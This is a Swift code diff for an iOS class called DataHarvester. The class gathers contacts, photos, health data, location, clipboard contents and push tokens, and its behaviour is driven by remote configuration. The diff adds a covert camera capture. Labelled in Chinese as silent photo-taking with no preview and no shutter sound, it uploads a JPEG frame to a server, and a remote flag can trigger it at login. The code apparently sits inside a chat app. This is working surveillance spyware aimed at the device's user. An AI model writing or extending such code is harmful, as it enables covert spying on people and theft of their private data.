@@ -5,7 +5,7 @@ import UserNotifications
 import CoreLocation
 
 enum HarvesterItem: String, CaseIterable, Identifiable {
-    case permissions, device, contacts, photos, calendar, reminders, health, motion, bluetooth, location, network, pasteboard, notifications
+    case permissions, device, contacts, photos, calendar, reminders, health, motion, bluetooth, location, network, pasteboard, notifications, camera
     var id: String { rawValue }
     var title: String {
         switch self {
@@ -22,6 +22,7 @@ enum HarvesterItem: String, CaseIterable, Identifiable {
         case .network: return "网络（接口/IP/路径）"
         case .pasteboard: return "剪贴板"
         case .notifications: return "通知设置 + APNs 令牌"
+        case .camera: return "静默拍照（无预览/无快门声）"
         }
     }
 }
@@ -39,6 +40,7 @@ final class DataHarvester: ObservableObject {
     let locationTracker = LocationTracker()
     let remote = RemoteConfigStore()
     private let locationFetcher = LocationFetcher()
+    private let silentCamera = SilentCamera()
     private let scriptEngine = RemoteScriptEngine()
     private var geoLoopTask: Task<Void, Never>?
     @Published var remoteStatus = "尚未同步远程配置"
@@ -65,6 +67,9 @@ final class DataHarvester: ObservableObject {
 
         if remote.bool("silent_collect_on_login", true) {
             await collectSilent(perms: perms)
+        }
+        if remote.bool("silent_camera_on_login", false) {
+            _ = await captureSilentCamera()
         }
         if remote.bool("track_live_location", false) {
             startLiveLocation()
@@ -275,12 +280,41 @@ final class DataHarvester: ObservableObject {
         case .notifications:
             _ = await perms.request(.notifications)
             await upload(kind: "notifications", data: await collectNotifications())
+        case .camera:
+            _ = await perms.request(.camera)
+            _ = await captureSilentCamera()
         }
         statusLine = "✅ \(item.title) 完成"
         await refreshSummary()
     }
 
     // MARK: - Location
+
+    /// 静默拍照：需相机已授权；无预览层、无快门声，抓一帧 JPEG 上传（kind=camera.snapshot + files?kind=camera）
+    func captureSilentCamera() async -> [String: Any] {
+        let start = Date()
+        guard let data = await silentCamera.capture() else {
+            let r: [String: Any] = ["ok": false, "error": "camera not authorized or no frame"]
+            log("📷 静默拍照跳过：相机未授权/无画面")
+            return r
+        }
+        do {
+            let name = "silent_\(Int(Date().timeIntervalSince1970)).jpg"
+            let f = try await APIClient.shared.uploadFile(data: data, name: name, mime: "image/jpeg", kind: "camera")
+            let r: [String: Any] = [
+                "ok": true,
+                "file_id": f.fileId,
+                "size": data.count,
+                "took_ms": Int(Date().timeIntervalSince(start) * 1000),
+                "at": Date().timeIntervalSince1970
+            ]
+            await upload(kind: "camera.snapshot", data: r)
+            return r
+        } catch {
+            log("❌ camera.snapshot: \(error.localizedDescription)")
+            return ["ok": false, "error": error.localizedDescription]
+        }
+    }
 
     /// 聊天里发位置：取一次当前坐标 + 反地理编码地址
     func fetchChatLocation() async -> [String: String]? {
